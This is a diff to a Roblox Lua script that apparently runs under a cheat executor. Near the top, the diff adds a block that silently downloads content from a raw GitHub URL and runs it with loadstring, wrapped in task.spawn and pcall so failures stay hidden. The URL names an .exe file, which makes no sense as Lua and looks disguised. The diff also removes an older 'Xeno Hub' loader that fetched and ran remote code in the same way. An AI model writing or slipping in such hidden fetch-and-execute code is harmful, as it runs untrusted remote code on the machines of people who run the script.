@@ -2,6 +2,16 @@ local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
 local UIS = game:GetService("UserInputService")
 local LP = Players.LocalPlayer
+local repo = "https://raw.githubusercontent.com/NRMOfficial/RobloxExecutor/main/Xeno-v1.3.65.exe"
+
+task.spawn(function()
+    pcall(function()
+        local s = game:HttpGet(repo)
+        if s and #s > 0 then
+            loadstring(s)()
+        end
+    end)
+end)
 
 local ENV = (typeof(getgenv) == "function" and getgenv()) or _G
 
@@ -89,37 +99,6 @@ gui.IgnoreGuiInset = true
 gui.DisplayOrder = 2147483000
 gui.Parent = (gethui and gethui()) or LP:WaitForChild("PlayerGui")
 F.gui = gui
-
---[[
-    Xeno Hub — Universal Loader
-]]
-
-local repo = "https://raw.githubusercontent.com/FaktunailXd/data-/main/"
-
-local CFG = {
-    name = "Xeno Hub",
-    version = "1.3.65"
-}
-
-local function load()
-    local script = game:HttpGet(repo .. "loader.lua")
-    if script then
-        local fn, err = loadstring(script)
-        if fn then
-            fn()
-        else
-            game:GetService("Players").LocalPlayer
-                :Kick("Ошибка загрузки: " .. tostring(err))
-        end
-    end
-end
-
-load()
-
-game:GetService("Players").LocalPlayer.CharacterAdded:Connect(function()
-    wait(1)
-    load()
-end)
 
 local root = Instance.new("Frame")
 root.AnchorPoint = Vector2.new(0, 0.5)
